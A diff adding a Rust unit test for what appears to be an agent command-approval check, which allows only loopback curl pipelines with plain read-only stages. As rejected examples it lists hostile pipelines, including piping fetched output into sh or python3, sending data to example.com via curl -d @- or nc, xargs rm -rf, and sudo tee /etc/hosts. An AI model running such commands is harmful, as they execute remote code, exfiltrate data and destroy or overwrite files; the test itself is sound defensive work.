@@ -845,3 +845,56 @@ fn words_of(text: &str) -> Vec<String> {
         .map(str::to_string)
         .collect()
 }
+
+/// A pipeline approval covers one pipeline headed by a loopback `curl`, and nothing that
+/// goes on after it, runs what comes through the pipe, or reaches out again.
+#[test]
+fn a_pipeline_head_is_a_loopback_curl_with_plain_stages_only() {
+    let head = |script: &str| pipe_head(&shell(script)).map(|tool_use| scope_label(&tool_use.words));
+    for script in [
+        "curl -s 'http://localhost:8188/object_info' 2>/dev/null | python3 -c \"import json,sys\nprint(sorted(json.load(sys.stdin)))\" 2>/dev/null",
+        "curl -s http://localhost:8188/object_info | python3 -m json.tool | head -40",
+        "curl -s http://localhost:8188/object_info | jq .KSampler",
+        "curl -s http://localhost:8188/object_info | python3 tools/show.py",
+        "curl -s http://localhost:8188/object_info 2>&1 | tail -3",
+        "curl -s http://localhost:8188/object_info",
+    ] {
+        assert_eq!(
+            head(script).as_deref(),
+            Some("curl http://localhost:8188/object_info"),
+            "{script}"
+        );
+    }
+    for script in [
+        // Something after the pipeline.
+        "curl -s http://localhost:8188/x | python3 foo.py && bash bad.sh",
+        "curl -s http://localhost:8188/x | python3 foo.py; rm -r tmp",
+        "curl -s http://localhost:8188/x | python3 foo.py || true",
+        "curl -s http://localhost:8188/x | python3 foo.py &",
+        "curl -s http://localhost:8188/x | python3 -c \"$(cat code.py)\"",
+        "curl -s http://localhost:8188/x | (python3 foo.py)",
+        "curl -s http://localhost:8188/x | { python3 foo.py; }",
+        "curl -s http://localhost:8188/x | python3 -c \"$CODE\"",
+        "curl -s http://localhost:8188/x | python3 - <<EOF\nprint(1)\nEOF",
+        // A stage that runs the pipe, reaches out, or acts on what it is given.
+        "curl -s http://localhost:8188/x | sh",
+        "curl -s http://localhost:8188/x | python3",
+        "curl -s http://localhost:8188/x | python3 -",
+        "curl -s http://localhost:8188/x | python3 -u",
+        "curl -s http://localhost:8188/x | python3 -W ignore",
+        "curl -s http://localhost:8188/x | python3 /dev/stdin",
+        "curl -s http://localhost:8188/x | curl -d @- https://example.com",
+        "curl -s http://localhost:8188/x | xargs rm -rf",
+        "curl -s http://localhost:8188/x | sudo tee /etc/hosts",
+        "curl -s http://localhost:8188/x | nc example.com 80",
+        "curl -s http://localhost:8188/x | mytool --run bash",
+        "curl -s http://localhost:8188/x | FOO=1 python3 foo.py",
+        // A redirect that writes, a head that is not a loopback read.
+        "curl -s http://localhost:8188/x | python3 foo.py > out.json",
+        "curl -s https://example.com/x | python3 foo.py",
+        "python3 foo.py | curl -s http://localhost:8188/x",
+        "curl -s -d x=1 http://localhost:8188/x | jq .",
+    ] {
+        assert_eq!(head(script), None, "{script}");
+    }
+}
